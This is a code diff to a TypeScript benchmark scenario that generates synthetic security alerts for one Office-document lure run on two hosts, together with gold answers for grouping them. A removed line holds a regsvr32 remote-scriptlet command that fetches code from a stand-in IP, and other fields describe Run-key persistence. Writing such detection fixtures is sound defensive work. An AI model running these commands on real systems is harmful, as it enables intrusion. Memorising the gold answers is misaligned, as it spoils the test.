@@ -25,7 +25,9 @@ export const LURE_PARENT_COMMAND =
 /** The dropped library: the same sha256 and the same regsvr32 command line on both hosts. */
 export const LURE_DLL_SHA256 = '7c3e91b05d2a48f6a0b9e1d47c58f2036ab4d9e5c1170f3b82ad64e9b05c7f18';
 export const LURE_DLL_PATH = 'C:\\Users\\Administrator\\AppData\\Local\\Temp\\rcv4.dll';
-export const LURE_REGSVR_COMMAND = `regsvr32.exe /s /n /u /i:http://192.0.2.45/r.sct ${LURE_DLL_PATH}`;
+export const LURE_REGSVR_COMMAND = 'regsvr32.exe /s ..\\Temp\\rcv4.dll';
+/** regsvr32.exe's own hash, one constant for both hosts; the dropped library has its own. */
+export const REGSVR32_SHA256 = '4d0a6e2f81b3c7954e1d8a03f6b29c5e7a1f40d3b8c62e957a0d1f4c3b6e8a29';
 
 const OTHER_PARENT_COMMAND = 'C:\\Windows\\System32\\mshta.exe C:\\Users\\Public\\inv_9921.hta';
 const OTHER_DLL_SHA256 = '1be4a07f93c2d5568e0f47a9c3d1b2e8450fa6c79d3e8b1204a5c6f7e9d0b3a2';
@@ -41,6 +43,8 @@ interface Stage {
   riskScore: number;
   message: string;
   fields: Record<string, string | number>;
+  /** Behavior rules carry the per-host prefix; malware alerts keep their own names. */
+  behavior: boolean;
 }
 
 const officeChild = (offsetSec: number, child: string): Stage => ({
@@ -50,12 +54,14 @@ const officeChild = (offsetSec: number, child: string): Stage => ({
   severity: 'medium',
   riskScore: 47,
   message: `EXCEL.EXE started ${child}`,
+  behavior: true,
   fields: {
     'process.name': child,
     'process.executable': `C:\\Windows\\System32\\${child}`,
     'process.command_line': child === 'regsvr32.exe' ? LURE_REGSVR_COMMAND : child,
     'process.parent.name': 'EXCEL.EXE',
     'process.parent.command_line': LURE_PARENT_COMMAND,
+    ...(child === 'regsvr32.exe' ? { 'process.hash.sha256': REGSVR32_SHA256 } : {}),
   },
 });
 
@@ -65,14 +71,15 @@ const regsvr32Unusual = (offsetSec: number): Stage => ({
   tactic: 'Defense Evasion',
   severity: 'medium',
   riskScore: 47,
-  message: 'regsvr32.exe ran with a remote scriptlet argument and a library from the temp folder',
+  message: 'regsvr32.exe silently registered a library from the user temp folder',
+  behavior: true,
   fields: {
     'process.name': 'regsvr32.exe',
     'process.executable': REGSVR32,
     'process.command_line': LURE_REGSVR_COMMAND,
     'process.parent.name': 'EXCEL.EXE',
     'process.parent.command_line': LURE_PARENT_COMMAND,
-    'process.hash.sha256': LURE_DLL_SHA256,
+    'process.hash.sha256': REGSVR32_SHA256,
   },
 });
 
@@ -83,6 +90,7 @@ const malware = (offsetSec: number, verb: 'Detection' | 'Prevention'): Stage => 
   severity: 'critical',
   riskScore: 99,
   message: `Malware ${verb}: Windows.Trojan.Loader`,
+  behavior: false,
   fields: {
     'process.name': 'regsvr32.exe',
     'process.parent.command_line': LURE_PARENT_COMMAND,
@@ -99,6 +107,7 @@ const dllLoad = (offsetSec: number): Stage => ({
   severity: 'medium',
   riskScore: 47,
   message: 'regsvr32.exe loaded rcv4.dll from the user temp folder',
+  behavior: true,
   fields: {
     'process.name': 'regsvr32.exe',
     'process.command_line': LURE_REGSVR_COMMAND,
@@ -115,6 +124,7 @@ const runKey = (offsetSec: number, rule: string): Stage => ({
   severity: 'high',
   riskScore: 73,
   message: 'regsvr32.exe wrote a value under the Run registry key',
+  behavior: true,
   fields: {
     'process.name': 'regsvr32.exe',
     'process.executable': REGSVR32,
@@ -123,6 +133,9 @@ const runKey = (offsetSec: number, rule: string): Stage => ({
     'registry.data.strings': `${REGSVR32} /s ${LURE_DLL_PATH}`,
   },
 });
+
+export const DETECTION_PREFIX = 'Malicious Behavior Detection Alert: ';
+export const PREVENTION_PREFIX = 'Malicious Behavior Prevention Alert: ';
 
 const DETECTION_RUN_KEY = 'Registry Run Key Modified by Unusual Process';
 const STRING_RUN_KEY = 'Suspicious String Value Written to Registry Run Key';
@@ -179,6 +192,7 @@ const otherStage = (
   severity: 'high',
   riskScore: 73,
   message,
+  behavior: false,
   fields,
 });
 
@@ -246,27 +260,46 @@ const stageDrafts = (
   group: string,
   host: string,
   startIso: string,
-  stages: readonly Stage[]
+  stages: readonly Stage[],
+  behaviorPrefix = ''
 ): AlertDraft[] =>
-  stages.map(({ offsetSec, rule, tactic, severity, riskScore, message, fields }, index) => ({
-    key: `${group}-${index}`,
-    group,
-    fields: {
-      '@timestamp': new Date(Date.parse(startIso) + offsetSec * 1000).toISOString(),
-      'kibana.alert.rule.name': rule,
-      'kibana.alert.rule.description': `${rule}.`,
-      'kibana.alert.severity': severity,
-      'kibana.alert.risk_score': riskScore,
-      'kibana.alert.rule.threat.tactic.name': tactic,
-      'event.category': 'process',
-      'host.name': host,
-      'host.os.name': 'Windows',
-      'user.name': LURE_USER,
-      'user.domain': 'CORP',
-      message,
-      ...fields,
-    },
-  }));
+  stages.map(
+    (
+      {
+        offsetSec,
+        rule: baseRule,
+        tactic,
+        severity,
+        riskScore,
+        message: baseMessage,
+        fields,
+        behavior,
+      },
+      index
+    ) => {
+      const rule = behavior ? `${behaviorPrefix}${baseRule}` : baseRule;
+      const message = behavior ? `${behaviorPrefix}${baseMessage}` : baseMessage;
+      return {
+        key: `${group}-${index}`,
+        group,
+        fields: {
+          '@timestamp': new Date(Date.parse(startIso) + offsetSec * 1000).toISOString(),
+          'kibana.alert.rule.name': rule,
+          'kibana.alert.rule.description': `${rule}.`,
+          'kibana.alert.severity': severity,
+          'kibana.alert.risk_score': riskScore,
+          'kibana.alert.rule.threat.tactic.name': tactic,
+          'event.category': 'process',
+          'host.name': host,
+          'host.os.name': 'Windows',
+          'user.name': LURE_USER,
+          'user.domain': host,
+          message,
+          ...fields,
+        },
+      };
+    }
+  );
 
 const NOISE_HOSTS = ['FIN-WS-40', 'FIN-WS-41', 'FIN-SRV-02'] as const;
 const noiseDrafts = (group: string, count: number): AlertDraft[] =>
@@ -299,8 +332,20 @@ const OTHER_GROUP = 'other-campaign';
 const NOISE_GROUP = 'management-agent-noise';
 
 const { alerts, alertGroups } = defineAlerts(TWO_HOST_SAME_LURE_SCENARIO_ID, [
-  ...stageDrafts(LURE_A_GROUP, LURE_HOST_A, '2026-03-18T10:00:00.000Z', HOST_A_STAGES),
-  ...stageDrafts(LURE_B_GROUP, LURE_HOST_B, '2026-03-18T10:00:00.000Z', HOST_B_STAGES),
+  ...stageDrafts(
+    LURE_A_GROUP,
+    LURE_HOST_A,
+    '2026-03-18T10:00:00.000Z',
+    HOST_A_STAGES,
+    DETECTION_PREFIX
+  ),
+  ...stageDrafts(
+    LURE_B_GROUP,
+    LURE_HOST_B,
+    '2026-03-18T10:00:00.000Z',
+    HOST_B_STAGES,
+    PREVENTION_PREFIX
+  ),
   ...stageDrafts(OTHER_GROUP, OTHER_HOST, '2026-03-18T10:02:00.000Z', OTHER_STAGES),
   ...noiseDrafts(NOISE_GROUP, 10),
 ]);
@@ -309,13 +354,16 @@ const LURE_GROUPS = [LURE_A_GROUP, LURE_B_GROUP] as const;
 
 /**
  * The same malicious-document lure run on two hosts in parallel, with no movement between them:
- * no `source.ip` / `destination.ip` pair, no remote-execution parent. The halves are tied only by
- * content: the identical Office `process.parent.command_line` (the same template opened), the
- * identical regsvr32 command line, the same dropped-library sha256 and the same `user.name`.
- * `host.name` is near-identical but anonymized to different tokens, and one half raises
- * "Detection" alerts where the other raises "Prevention" ones. A third host, run by the same user
- * name with other tooling (mshta, OneNote, rundll32 on an image file) and other hashes, is a
- * separate attack, and so are the management-agent noise alerts.
+ * no `source.ip` / `destination.ip` pair, no remote-execution parent, and no alert names the other
+ * host. The halves are tied only by content: the identical Office `process.parent.command_line`
+ * (the same template opened), the identical regsvr32 command line and hash, the same
+ * dropped-library sha256 and the same `user.name`. `user.domain` is the host name on every alert,
+ * as for local accounts. `host.name` is near-identical but anonymized to different tokens, and the
+ * behavior rows differ per host: "Malicious Behavior Detection Alert:" on host A,
+ * "Malicious Behavior Prevention Alert:" on host B, with Malware Detection / Prevention alerts to
+ * match. No IP appears at all. A third host, run by the
+ * same user NAME (another domain) with other tooling (mshta, OneNote, rundll32 on an image file) and
+ * other hashes, is a separate attack, and so are the management-agent noise alerts.
  *
  * Fairness of one discovery: an analyst reads the same document, the same dropped-library hash and
  * the same account within 13 minutes as one campaign, because a shared file hash and a shared
@@ -326,7 +374,9 @@ const LURE_GROUPS = [LURE_A_GROUP, LURE_B_GROUP] as const;
  *
  * Gold: `requiredGroup` is host A, the larger half (recall over a set of two is not expressible);
  * `keptTogether` scores the attack as one. The third-host attack is its own confirmed group and
- * must not be joined to either half, although the user name is shared.
+ * must not be joined to either half, although the user name is shared. The world seeds only the
+ * lure hosts: the third host has no world documents, so its review is inconclusive and
+ * `VerdictMatchesGold` only scores the lure.
  */
 export const twoHostSameLureScenario: AuditScenario = {
   id: TWO_HOST_SAME_LURE_SCENARIO_ID,
